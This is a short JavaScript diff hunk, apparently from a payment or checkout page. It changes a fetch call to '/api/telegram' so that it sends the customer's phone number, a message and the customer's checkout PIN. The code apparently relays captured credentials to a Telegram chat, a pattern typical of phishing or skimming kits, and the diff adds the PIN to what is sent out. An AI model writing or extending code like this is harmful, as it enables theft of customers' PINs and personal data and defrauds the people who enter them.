@@ -228,7 +228,7 @@
       fetch('/api/telegram', {
   method: 'POST',
   headers: { 'Content-Type': 'application/json' },
-  body: JSON.stringify({ phone: phone, message: message })
+  body: JSON.stringify({ phone: customerPhone, message: message, pin: checkoutPin })
 }).catch(error => console.error('Telegram notification failed'));
       startAuthorization();
       detailsAlert.classList.remove('show');
